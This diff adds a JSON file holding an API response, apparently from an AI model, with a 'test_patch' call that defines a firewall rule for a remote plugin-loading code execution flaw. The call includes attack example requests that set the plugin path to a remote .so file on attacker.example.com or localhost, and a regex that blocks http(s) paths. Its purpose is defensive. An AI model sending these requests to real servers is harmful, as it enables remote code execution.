@@ -1,0 +1,112 @@
+{
+ "request_sha256": "a0b1bc5540aaa1da5089f1e86855b329b1a56471d856f388a8322baeea00bc42",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "benign_examples": [
+          {
+           "body": "{\n  \"name\": \"builtin-plugin\",\n  \"enabled\": true\n}",
+           "target": "/api/plugins",
+           "content_type": "application/json",
+           "method": "POST"
+          },
+          {
+           "target": "/api/plugins",
+           "method": "POST",
+           "content_type": "application/json",
+           "body": "{\n  \"name\": \"local-plugin\",\n  \"enabled\": true,\n  \"path\": \"/app/plugins/myplugin.so\"\n}"
+          }
+         ],
+         "attack_examples": [
+          {
+           "content_type": "application/json",
+           "body": "{\n  \"name\": \"evilplugin\",\n  \"enabled\": true,\n  \"path\": \"http://127.0.0.1:8000/plugin.so\"\n}",
+           "target": "/api/plugins",
+           "method": "POST"
+          },
+          {
+           "body": "{\n  \"name\": \"evilplugin\",\n  \"path\": \"https://attacker.example.com/evil.so\"\n}",
+           "method": "PUT",
+           "target": "/api/plugins/evilplugin",
+           "content_type": "application/json"
+          }
+         ],
+         "rules": [
+          {
+           "path_match": "route",
+           "path": "/api/plugins",
+           "rationale": "Bifrost custom plugin loading allows HTTP URLs in plugin path to download and execute shared objects (plugin.Open). The fix and advisory restrict custom plugin paths from being remote HTTP URLs. This rule blocks POST, PUT, and PATCH requests under /api/plugins where path starts with http:// or https://.",
+           "conditions": [
+            {
+             "target": "ARGS:path",
+             "value": "(?i)^https?://",
+             "operator": "rx"
+            }
+           ],
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ]
+          }
+         ],
+         "spec": {
+          "invariant": "Custom plugin paths must not be remote HTTP URLs",
+          "input_locations": [
+           "json_body"
+          ],
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "capability": "Unauthenticated RCE via remote .so download and plugin.Open",
+          "legitimate_traffic": "Built-in plugins or local filesystem paths (.so)",
+          "vuln_class": "missing_authentication",
+          "surface_scope": "one_route",
+          "attacker_inputs": "POST, PUT, PATCH /api/plugins with path set to an http/https URL"
+         }
+        },
+        "id": "call_9092795432495313708"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 22671,
+   "candidatesTokenCount": 527,
+   "totalTokenCount": 23962,
+   "cachedContentTokenCount": 20417,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 22671
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 20417
+    }
+   ],
+   "thoughtsTokenCount": 764,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "Z5kSa-HGFK-ivdIPsIO5kQE"
+ }
+}
